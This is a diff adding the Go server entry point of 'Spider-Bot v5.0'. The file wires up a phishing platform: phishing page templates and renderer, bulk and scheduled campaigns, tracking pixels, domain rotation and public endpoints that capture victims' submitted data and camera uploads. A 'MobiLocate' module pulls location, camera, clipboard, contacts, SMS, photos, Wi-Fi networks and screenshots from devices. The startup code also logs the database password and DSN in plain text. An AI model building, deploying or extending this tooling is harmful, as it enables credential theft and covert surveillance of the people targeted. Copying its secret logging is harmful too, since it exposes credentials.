@@ -1,0 +1,504 @@
+package main
+
+import (
+	"fmt"
+	"os"
+	"os/signal"
+	"spider-bot/internal/config"
+	"spider-bot/internal/database"
+	templatengine "spider-bot/internal/engine"
+	"spider-bot/internal/handlers"
+	"spider-bot/internal/middleware"
+	"spider-bot/internal/services"
+	"spider-bot/internal/ws"
+	"strings"
+	"time"
+
+	"github.com/gofiber/fiber/v3"
+	"github.com/gofiber/fiber/v3/middleware/cors"
+	fiberlogger "github.com/gofiber/fiber/v3/middleware/logger"
+	fiberrecover "github.com/gofiber/fiber/v3/middleware/recover"
+	"github.com/gofiber/template/html/v2"
+	"github.com/rs/zerolog"
+	"github.com/rs/zerolog/log"
+)
+
+func allowedOrigins(cfg *config.Config) []string {
+	if raw := strings.TrimSpace(os.Getenv("ALLOWED_ORIGINS")); raw != "" {
+		parts := strings.Split(raw, ",")
+		out := make([]string, 0, len(parts))
+		for _, p := range parts {
+			if p = strings.TrimSpace(p); p != "" {
+				out = append(out, p)
+			}
+		}
+		if len(out) > 0 {
+			return out
+		}
+	}
+
+	origins := []string{"http://localhost:8080", "http://127.0.0.1:8080"}
+	if cfg != nil && strings.TrimSpace(cfg.BaseURL) != "" {
+		origins = append(origins, strings.TrimRight(cfg.BaseURL, "/"))
+	}
+	return origins
+}
+
+func main() {
+	// Initialize logger
+	zerolog.TimeFieldFormat = zerolog.TimeFormatUnix
+	log.Logger = log.With().Caller().Logger()
+
+	// Load configuration
+	cfg := config.Load()
+
+	// Debug: dump loaded config
+	log.Info().
+		Str("DB_HOST", cfg.DBHost).
+		Str("DB_PORT", cfg.DBPort).
+		Str("DB_NAME", cfg.DBName).
+		Str("DB_USER", cfg.DBUser).
+		Str("DB_PASSWORD", cfg.DBPassword).
+		Str("DB_SSLMODE", cfg.DBSSLMode).
+		Str("REDIS_URL", cfg.RedisURL).
+		Str("PORT", cfg.Port).
+		Msg("Configuration loaded")
+	DSN := cfg.DSN()
+	log.Info().Str("DSN", DSN).Msg("PostgreSQL DSN")
+
+	// Set global config for middleware
+	middleware.SetGlobalConfig(cfg)
+
+	// Setup database connections
+	if err := database.ConnectPostgres(cfg); err != nil {
+		log.Fatal().Err(err).Msg("Failed to connect to PostgreSQL")
+	}
+	if err := database.ConnectRedis(cfg); err != nil {
+		log.Fatal().Err(err).Msg("Failed to connect to Redis")
+	}
+
+	// Initialize auto-migrations
+	database.AutoMigrate()
+
+	// Seed admin user if not exists
+	database.SeedDefaultAdmin()
+
+	// Seed initial data: categories, templates, targets, photos
+	database.SeedInitialData()
+
+	// Create template engine for server-rendered pages only (layouts/)
+	engine := html.New("./templates/layouts", ".html")
+	engine.Reload(true) // Enable hot reload in development
+
+	// Create Fiber app
+	app := fiber.New(fiber.Config{
+		Views:         engine,
+		CaseSensitive: false,
+		StrictRouting: false,
+		ServerHeader:  "Spider-Bot",
+		AppName:       "Spider-Bot v5.0",
+	})
+
+	// Global middlewares
+	// CORS is restricted to explicitly allowed origins. The admin panel is
+	// same-origin, so the browser never needs a wildcard.
+	app.Use(cors.New(cors.Config{
+		AllowOrigins:     allowedOrigins(cfg),
+		AllowMethods:     []string{"GET", "POST", "PUT", "DELETE", "PATCH", "OPTIONS"},
+		AllowHeaders:     []string{"Origin", "Content-Type", "Accept", "Authorization", "X-Requested-With"},
+		ExposeHeaders:    []string{"X-Request-Id"},
+		AllowCredentials: true,
+		MaxAge:           3600,
+	}))
+	app.Use(fiberlogger.New())
+	app.Use(fiberrecover.New())
+	app.Use(middleware.AuditLog())
+
+	// API routes with rate limiting (skip if Redis unavailable)
+	api := app.Group("/api", middleware.RateLimit(cfg.RateLimitWindow, cfg.RateLimitMax))
+
+	// Static assets: /static/css/app.css -> ./static/css/app.css
+	app.Get("/static/*", func(c fiber.Ctx) error {
+		rel := strings.TrimPrefix(c.Path(), "/static")
+		if strings.Contains(rel, "..") {
+			return c.Status(fiber.StatusForbidden).SendString("Forbidden")
+		}
+		filePath := "./static" + rel
+		if info, err := os.Stat(filePath); err != nil || info.IsDir() {
+			return c.Status(fiber.StatusNotFound).SendString("Not Found")
+		}
+		return c.SendFile(filePath)
+	})
+
+	// PWA: manifest.json + service worker
+	app.Get("/manifest.json", func(c fiber.Ctx) error {
+		return c.SendFile("./static/manifest.json")
+	})
+
+	// Initialize services
+	authService := services.NewAuthService(cfg)
+	templateService := services.NewTemplateService()
+	campaignService := services.NewCampaignServiceNil()
+	photoService := services.NewPhotoService(cfg)
+	zeroClickService := services.NewZeroClickService()
+	mobilocateService := services.NewMobiLocateService()
+	analyticsService := services.NewAnalyticsService()
+	notificationService := services.NewNotificationService(cfg)
+	schedulerService := services.NewSchedulerService(notificationService)
+	domainService := services.NewDomainService()
+	workflowService := services.NewWorkflowService(cfg)
+	abTestService := services.NewABTestService()
+	autoReplyService := services.NewAutoReplyService(notificationService)
+	bulkSendService := services.NewBulkSendService(notificationService)
+	webhookService := services.NewWebhookService()
+	webhookHandler := handlers.NewWebhookHandler(webhookService)
+
+	// Channel Delivery Service (nil-safe — works without Redis for local dev)
+	var channelDeliveryService *services.ChannelDeliveryService
+	if cfg != nil {
+		channelDeliveryService = services.NewChannelDeliveryService(cfg)
+	}
+
+	// LINE Bot service (nil-safe — only works when LINE_CHANNEL_ID is configured)
+	var lineBotService *services.LineBotService
+	if cfg.LINEChannelID != "" {
+		lineBotService = services.NewLineBotService(cfg.LINEChannelID, cfg.LINEChannelSecret, cfg.LINEAccessToken, cfg.LIFFID)
+	}
+
+	// Start the campaign scheduler
+	schedulerService.Start()
+
+	// WebSocket hub
+	hub := ws.NewHub()
+	go hub.Run()
+
+	// Initialize handlers
+	authHandler := handlers.NewAuthHandler(authService, cfg)
+	campaignHandler := handlers.NewCampaignHandler(campaignService, workflowService, notificationService, schedulerService, autoReplyService, webhookService)
+	targetHandler := handlers.NewTargetHandler()
+	photoHandler := handlers.NewPhotoHandler(photoService)
+	zeroClickHandler := handlers.NewZeroClickHandler(zeroClickService)
+	mobilocateHandler := handlers.NewMobiLocateHandler(mobilocateService)
+	analyticsHandler := handlers.NewAnalyticsHandler(analyticsService)
+	adminHandler := handlers.NewAdminHandler(authService, domainService, notificationService)
+	// AdminAPIHandler serves the JSON API; AdminHandler serves the HTML pages.
+	adminAPIHandler := handlers.NewAdminAPIHandler(authService, domainService, notificationService)
+	wsHandler := handlers.NewWebSocketHandler(hub, notificationService)
+	abTestHandler := handlers.NewABTestHandler(abTestService)
+	autoReplyHandler := handlers.NewAutoReplyHandler(autoReplyService)
+	bulkSendHandler := handlers.NewBulkSendHandler(bulkSendService)
+	channelDeliveryHandler := handlers.NewChannelDeliveryHandler(channelDeliveryService)
+	lineBotHandler := handlers.NewLineBotHandler(lineBotService)
+
+	// ========== Template Renderer Engine ==========
+	// Initialize the dynamic template renderer for phishing pages
+	renderEngine := templatengine.NewRenderer()
+
+	// ========== Template Handler (needs renderEngine) ==========
+	templateHandler := handlers.NewTemplateHandler(templateService, renderEngine)
+
+	// ========== Capture Handler ==========
+	// Handles dynamic landing page rendering: /s/:code → render template with variable substitution
+	captureHandler := handlers.NewCaptureHandler(renderEngine)
+
+	// ========== API Routes ==========
+	// Auth
+	api.Post("/auth/login", authHandler.Login)
+	api.Post("/auth/register", authHandler.Register)
+	api.Post("/auth/logout", authHandler.Logout)
+	api.Post("/auth/refresh", authHandler.Refresh)
+	api.Post("/auth/forgot-password", authHandler.ForgotPassword)
+	api.Post("/auth/reset-password", authHandler.ResetPassword)
+	api.Post("/auth/2fa/setup", authHandler.Setup2FA)
+	api.Post("/auth/2fa/verify", authHandler.Verify2FA)
+	api.Get("/auth/me", middleware.Auth(), authHandler.Me)
+
+	// Phishing Module
+	phishing := api.Group("/phishing")
+	phishing.Get("/templates", templateHandler.ListTemplates)
+	phishing.Get("/templates/category/:category", templateHandler.ListTemplatesByCategory)
+	phishing.Get("/templates/:slug", templateHandler.GetTemplate)
+	phishing.Post("/templates", middleware.Auth(), templateHandler.CreateTemplate)
+	phishing.Put("/templates/:slug", middleware.Auth(), templateHandler.UpdateTemplate)
+	phishing.Get("/templates/:slug/preview", templateHandler.PreviewTemplate)
+	phishing.Delete("/templates/:slug", middleware.Auth(), templateHandler.DeleteTemplate)
+
+	phishing.Post("/campaigns", middleware.Auth(), campaignHandler.CreateCampaign)
+	phishing.Get("/campaigns", middleware.Auth(), campaignHandler.ListCampaigns)
+	phishing.Post("/campaigns/schedule", middleware.Auth(), campaignHandler.ScheduleCampaign)
+	phishing.Get("/campaigns/scheduled", middleware.Auth(), campaignHandler.ListScheduledCampaigns)
+	phishing.Get("/campaigns/:id", middleware.Auth(), campaignHandler.GetCampaign)
+	phishing.Put("/campaigns/:id", middleware.Auth(), campaignHandler.UpdateCampaign)
+	phishing.Delete("/campaigns/:id", middleware.Auth(), campaignHandler.DeleteCampaign)
+	phishing.Post("/campaigns/:id/cancel", middleware.Auth(), campaignHandler.CancelCampaign)
+	phishing.Post("/campaigns/bulk", middleware.Auth(), campaignHandler.BulkCreateCampaigns)
+	phishing.Post("/campaigns/:id/send", middleware.Auth(), campaignHandler.SendCampaign)
+	phishing.Get("/campaigns/:id/analytics", middleware.Auth(), campaignHandler.GetCampaignAnalytics)
+	phishing.Get("/short/:code", campaignHandler.HandleShortLink)
+	phishing.Get("/track.gif", campaignHandler.TrackingPixel)
+
+	// A/B Testing Module
+	abTest := api.Group("/ab-test")
+	abTest.Post("/campaigns", middleware.Auth(), abTestHandler.CreateABTest)
+	abTest.Get("/campaigns", middleware.Auth(), abTestHandler.ListABTestCampaigns)
+	abTest.Get("/campaigns/:id", middleware.Auth(), abTestHandler.GetABTestComparison)
+	abTest.Put("/campaigns/:id", middleware.Auth(), abTestHandler.StopABTest)
+	abTest.Get("/capture/:campaignID", abTestHandler.CaptureABTestData)
+
+	// Auto-Reply Module
+	autoReply := api.Group("/auto-reply")
+	autoReply.Post("/rules", middleware.Auth(), autoReplyHandler.CreateAutoReplyRule)
+	autoReply.Get("/rules", middleware.Auth(), autoReplyHandler.ListAutoReplyRules)
+	autoReply.Get("/rules/:id", middleware.Auth(), autoReplyHandler.GetAutoReplyRule)
+	autoReply.Put("/rules/:id", middleware.Auth(), autoReplyHandler.UpdateAutoReplyRule)
+	autoReply.Delete("/rules/:id", middleware.Auth(), autoReplyHandler.DeleteAutoReplyRule)
+	autoReply.Post("/rules/:id/toggle", middleware.Auth(), autoReplyHandler.ToggleAutoReplyRule)
+	autoReply.Post("/trigger", middleware.Auth(), autoReplyHandler.ProcessTrigger)
+
+	// Bulk Send Module
+	bulkSend := api.Group("/bulk-send")
+	bulkSend.Post("/campaigns", middleware.Auth(), bulkSendHandler.CreateBulkCampaigns)
+
+	// Target Module
+	phishing.Get("/targets", middleware.Auth(), targetHandler.ListTargets)
+	phishing.Post("/targets", middleware.Auth(), targetHandler.CreateTarget)
+	phishing.Get("/targets/:id", middleware.Auth(), targetHandler.GetTarget)
+	phishing.Put("/targets/:id", middleware.Auth(), targetHandler.UpdateTarget)
+	phishing.Delete("/targets/:id", middleware.Auth(), targetHandler.DeleteTarget)
+
+	// Zero Click Module
+	zeroClick := api.Group("/zero-click")
+	zeroClick.Get("/campaigns", middleware.Auth(), zeroClickHandler.ListCampaigns)
+	zeroClick.Post("/campaigns", middleware.Auth(), zeroClickHandler.CreateCampaign)
+	zeroClick.Get("/campaigns/:id", middleware.Auth(), zeroClickHandler.GetCampaign)
+	zeroClick.Put("/campaigns/:id", middleware.Auth(), zeroClickHandler.UpdateCampaign)
+	zeroClick.Delete("/campaigns/:id", middleware.Auth(), zeroClickHandler.DeleteCampaign)
+	zeroClick.Post("/campaigns/:id/share", middleware.Auth(), zeroClickHandler.GenerateShareLink)
+
+	zeroClick.Get("/photos", photoHandler.ListPhotos)
+	zeroClick.Post("/photos", middleware.Auth(), photoHandler.UploadPhoto)
+	zeroClick.Get("/photos/:id", photoHandler.GetPhoto)
+	zeroClick.Put("/photos/:id", middleware.Auth(), photoHandler.UpdatePhoto)
+	zeroClick.Delete("/photos/:id", middleware.Auth(), photoHandler.DeletePhoto)
+	zeroClick.Get("/photo-categories", photoHandler.ListPhotoCategories)
+	zeroClick.Get("/photo-types", photoHandler.ListPhotoTypes)
+	zeroClick.Get("/photo-analytics", middleware.Auth(), photoHandler.GetPhotoAnalytics)
+
+	// Zero Click Stats & Analytics (auth required)
+	zeroClick.Get("/campaigns/:id/stats", middleware.Auth(), zeroClickHandler.GetCampaignStats)
+	zeroClick.Get("/campaigns/:id/analytics", middleware.Auth(), zeroClickHandler.GetCampaignAnalytics)
+	zeroClick.Get("/events/recent", middleware.Auth(), zeroClickHandler.ListRecentEvents)
+	zeroClick.Get("/comparison", middleware.Auth(), zeroClickHandler.CrossChannelComparison)
+
+	// Zero Click Tracking (public — no auth, on app root)
+	app.Get("/zero-click/track/pixel/:id", zeroClickHandler.TrackPixel)
+	app.Get("/zero-click/track/click/:id", zeroClickHandler.TrackClick)
+	app.Get("/zero-click/track/share/:id", zeroClickHandler.TrackShare)
+
+	// Zero Click Tracking (auth — legacy routes under API)
+	zeroClick.Get("/track/pixel/:id", zeroClickHandler.TrackPixel)
+	zeroClick.Get("/track/click/:id", zeroClickHandler.TrackClick)
+	zeroClick.Get("/track/share/:id", zeroClickHandler.TrackShare)
+
+	// Channel Delivery Module (auth required)
+	channelDelivery := api.Group("/channel-delivery")
+	channelDelivery.Post("/send", middleware.Auth(), channelDeliveryHandler.SendZeroClickCampaign)
+	channelDelivery.Get("/stats", middleware.Auth(), channelDeliveryHandler.GetChannelStats)
+	channelDelivery.Post("/queue/:channel/process", middleware.Auth(), channelDeliveryHandler.ProcessQueue)
+	channelDelivery.Get("/queue/status", middleware.Auth(), channelDeliveryHandler.GetQueueStatus)
+
+	// MobiLocate Module
+	mobilocate := api.Group("/mobilocate")
+	mobilocate.Post("/sessions", middleware.Auth(), mobilocateHandler.CreateSession)
+	mobilocate.Get("/sessions", middleware.Auth(), mobilocateHandler.ListSessions)
+	mobilocate.Get("/sessions/:id", middleware.Auth(), mobilocateHandler.GetSession)
+	mobilocate.Put("/sessions/:id", middleware.Auth(), mobilocateHandler.UpdateSessionStatus)
+	mobilocate.Delete("/sessions/:id", middleware.Auth(), mobilocateHandler.EndSession)
+	mobilocate.Get("/sessions/:id/position", middleware.Auth(), mobilocateHandler.GetPosition)
+	mobilocate.Post("/sessions/:id/position", middleware.Auth(), mobilocateHandler.UpdatePosition)
+	mobilocate.Get("/sessions/:id/history", middleware.Auth(), mobilocateHandler.GetHistory)
+	mobilocate.Get("/sessions/:id/data", middleware.Auth(), mobilocateHandler.GetDeviceData)
+	mobilocate.Get("/sessions/:id/device-data", middleware.Auth(), mobilocateHandler.GetDeviceDataSnapshot)
+	mobilocate.Post("/sessions/:id/camera", middleware.Auth(), mobilocateHandler.CaptureCamera)
+	mobilocate.Post("/sessions/:id/clipboard", middleware.Auth(), mobilocateHandler.GetClipboard)
+	mobilocate.Post("/sessions/:id/apps", middleware.Auth(), mobilocateHandler.GetInstalledApps)
+	mobilocate.Post("/sessions/:id/contacts", middleware.Auth(), mobilocateHandler.GetContacts)
+	mobilocate.Post("/sessions/:id/sms", middleware.Auth(), mobilocateHandler.GetSMS)
+	mobilocate.Post("/sessions/:id/photos", middleware.Auth(), mobilocateHandler.GetDevicePhotos)
+	mobilocate.Post("/sessions/:id/wifi", middleware.Auth(), mobilocateHandler.GetWiFiNetworks)
+	mobilocate.Post("/sessions/:id/screenshot", middleware.Auth(), mobilocateHandler.TakeScreenshot)
+
+	mobilocate.Get("/geofences", middleware.Auth(), mobilocateHandler.ListGeofences)
+	mobilocate.Post("/sessions/:id/pairing-code", middleware.Auth(), mobilocateHandler.CreatePairingCode)
+	mobilocate.Post("/geofences", middleware.Auth(), mobilocateHandler.CreateGeofence)
+	mobilocate.Put("/geofences/:id", middleware.Auth(), mobilocateHandler.UpdateGeofence)
+	mobilocate.Delete("/geofences/:id", middleware.Auth(), mobilocateHandler.DeleteGeofence)
+
+	// Webhook API (auth required)
+	webhooks := api.Group("/webhooks")
+	webhooks.Use(middleware.Auth())
+	webhooks.Get("", webhookHandler.ListWebhooks)
+	webhooks.Post("", webhookHandler.CreateWebhook)
+	webhooks.Put("/:id", webhookHandler.UpdateWebhook)
+	webhooks.Delete("/:id", webhookHandler.DeleteWebhook)
+	webhooks.Post("/:id/trigger", webhookHandler.TriggerWebhook)
+	webhooks.Post("/trigger", webhookHandler.TriggerCampaignWebhook)
+
+	// Admin & Analytics
+	admin := api.Group("/admin")
+	admin.Use(middleware.Auth(), middleware.RequireRole("admin", "manager"))
+	admin.Get("/dashboard", adminAPIHandler.GetDashboard)
+	admin.Get("/users", adminAPIHandler.ListUsers)
+	admin.Post("/users", adminAPIHandler.CreateUser)
+	admin.Put("/users/:id", adminAPIHandler.UpdateUser)
+	admin.Delete("/users/:id", adminAPIHandler.DeleteUser)
+	admin.Get("/domains", adminAPIHandler.ListDomains)
+	admin.Put("/domains/:id", adminHandler.UpdateDomain)
+	admin.Post("/domains/rotate", adminAPIHandler.RotateDomains)
+	admin.Get("/audit-log", adminAPIHandler.ListAuditLogs)
+	admin.Get("/settings", adminAPIHandler.GetSettings)
+	admin.Put("/settings", adminAPIHandler.UpdateSettings)
+
+	analytics := api.Group("/analytics")
+	analytics.Use(middleware.Auth())
+	analytics.Get("/realtime", analyticsHandler.GetRealtimeFeed)
+	analytics.Get("/campaigns", analyticsHandler.GetCampaignAnalyticsOverview)
+	analytics.Get("/geo", analyticsHandler.GetGeoDistribution)
+	analytics.Get("/devices", analyticsHandler.GetDeviceBreakdown)
+	analytics.Get("/timeline", analyticsHandler.GetTimeline)
+	analytics.Get("/export", analyticsHandler.ExportData)
+
+	// WebSocket
+	app.Get("/ws/realtime", wsHandler.HandleWebSocket)
+
+	// ========== Admin Dashboard Routes (HTMX) ==========
+
+	// Dashboard (auth required)
+	dashboard := app.Group("/admin", middleware.Auth())
+
+	// Auth pages (after group — these override group auth)
+	dashboard.Get("/login", adminHandler.ShowLogin)
+	dashboard.Get("/register", adminHandler.ShowRegister)
+	dashboard.Post("/login", adminHandler.Login)
+	dashboard.Post("/register", adminHandler.Register)
+
+	// Dashboard pages
+	dashboard.Get("/", adminHandler.ShowDashboard)
+	dashboard.Get("/dashboard", adminHandler.ShowDashboard)
+	dashboard.Get("/campaigns", adminHandler.ShowCampaigns)
+	dashboard.Get("/campaigns/new", adminHandler.ShowNewCampaign)
+	dashboard.Post("/campaigns", adminHandler.CreateCampaignHTML)
+	dashboard.Get("/templates", adminHandler.ShowTemplates)
+	dashboard.Get("/templates/new", adminHandler.ShowNewTemplate)
+	dashboard.Get("/templates/:slug/edit", adminHandler.ShowEditTemplate)
+	dashboard.Post("/templates", adminHandler.CreateTemplateHTML)
+	dashboard.Post("/templates/:slug/edit", adminHandler.UpdateTemplateHTML)
+	dashboard.Get("/photos", adminHandler.ShowPhotos)
+	dashboard.Post("/photos/upload", adminHandler.UploadPhotoHTML)
+	dashboard.Get("/mobilocate", adminHandler.ShowMobiLocate)
+	dashboard.Get("/analytics", adminHandler.ShowAnalytics)
+	dashboard.Get("/zero-click", adminHandler.ShowZeroClick)
+	dashboard.Get("/settings", adminHandler.ShowSettings)
+	dashboard.Post("/settings", adminHandler.UpdateSettingsHTML)
+	dashboard.Get("/audit-log", adminHandler.ShowAuditLog)
+	dashboard.Get("/ab-test", adminHandler.ShowABTest)
+	dashboard.Get("/users", adminHandler.ShowUsers)
+	dashboard.Get("/webhooks", webhookHandler.ShowWebhooks)
+	dashboard.Post("/webhooks", webhookHandler.CreateWebhook)
+	dashboard.Put("/webhooks/:id", webhookHandler.UpdateWebhook)
+	dashboard.Delete("/webhooks/:id", webhookHandler.DeleteWebhook)
+	dashboard.Post("/webhooks/:id/trigger", webhookHandler.TriggerWebhook)
+	dashboard.Post("/api/webhooks/trigger", webhookHandler.TriggerCampaignWebhook)
+	dashboard.Get("/logout", adminHandler.Logout)
+	fmt.Printf("[Routes] ALL ADMIN ROUTES REGISTERED\n")
+
+	// ========== Phishing Pages (tracking) ==========
+	app.Get("/s/:code", captureHandler.HandleLanding)
+	app.Get("/track.gif", campaignHandler.TrackingPixel)
+	// Serve camera photos from disk
+	app.Get("/data/photos/:campaignID/:filename", func(c fiber.Ctx) error {
+		campaignID := c.Params("campaignID")
+		filename := c.Params("filename")
+		// Basic path traversal protection
+		if strings.Contains(filename, "..") || strings.Contains(campaignID, "..") {
+			return c.Status(403).SendString("Forbidden")
+		}
+		filePath := "data/photos/" + campaignID + "/" + filename
+		return c.SendFile(filePath)
+	})
+
+	// Serve photo-library uploads
+	app.Get("/data/uploads/:filename", func(c fiber.Ctx) error {
+		filename := c.Params("filename")
+		if strings.Contains(filename, "..") || strings.ContainsAny(filename, "/\\") {
+			return c.Status(403).SendString("Forbidden")
+		}
+		return c.SendFile("data/uploads/" + filename)
+	})
+
+	app.Post("/api/data/capture", campaignHandler.CaptureData)
+	app.Post("/api/data/capture-v5", campaignHandler.CaptureDataV5)
+	app.Post("/api/data/camera-upload", campaignHandler.CameraUpload)
+	app.Post("/api/data/finalize", campaignHandler.FinalizeData)
+
+	// ========== MobiLocate Tracking Page ==========
+	app.Get("/mobilocate/track/:sessionID", mobilocateHandler.ShowTrackingPage)
+	app.Post("/mobilocate/sessions/:sessionID/data", mobilocateHandler.CaptureDeviceData)
+
+	// ========== MobiLocate Device API (public, pairing-code + token auth) ==========
+	app.Post("/mobilocate/pair", mobilocateHandler.PairDevice)
+	app.Post("/mobilocate/push", mobilocateHandler.PushLocation)
+	app.Post("/mobilocate/device-data", mobilocateHandler.PushDeviceData)
+
+	// ========== Health Check ==========
+	app.Get("/health", func(c fiber.Ctx) error {
+		return c.JSON(fiber.Map{
+			"status":    "ok",
+			"version":   "5.0.0",
+			"timestamp": time.Now().Unix(),
+		})
+	})
+
+	// ========== LINE Bot Routes ==========
+	// Public webhook endpoint (no auth required)
+	if lineBotHandler != nil {
+		app.Post("/line/webhook", lineBotHandler.Webhook)
+		api.Get("/line/health", lineBotHandler.Health)
+		api.Post("/line/reply", lineBotHandler.ReplyText)
+		api.Post("/line/push", lineBotHandler.PushText)
+		api.Get("/line/profile/:line_id", lineBotHandler.GetProfile)
+		api.Post("/line/notify", lineBotHandler.SendNotification)
+		api.Post("/line/template", lineBotHandler.SendTemplate)
+	}
+
+	app.Get("/", func(c fiber.Ctx) error {
+		return c.Redirect().To("/admin/dashboard")
+	})
+
+	// Graceful shutdown
+	go func() {
+		quit := make(chan os.Signal, 1)
+		signal.Notify(quit, os.Interrupt)
+		<-quit
+		log.Info().Msg("Shutting down server...")
+		if err := app.Shutdown(); err != nil {
+			log.Fatal().Err(err).Msg("Server forced to shutdown")
+		}
+	}()
+
+	addr := fmt.Sprintf(":%s", cfg.Port)
+	log.Info().Str("addr", addr).Msg("Spider-Bot v5.0 starting")
+	log.Info().Msg("About to call app.Listen...")
+
+	func() {
+		defer func() {
+			if r := recover(); r != nil {
+				log.Fatal().Interface("panic", r).Msg("app.Listen panicked")
+			}
+		}()
+		if err := app.Listen(addr); err != nil {
+			log.Fatal().Err(err).Str("addr", addr).Msg("Server failed to start")
+		}
+	}()
+	log.Info().Msg("app.Listen returned")
+}
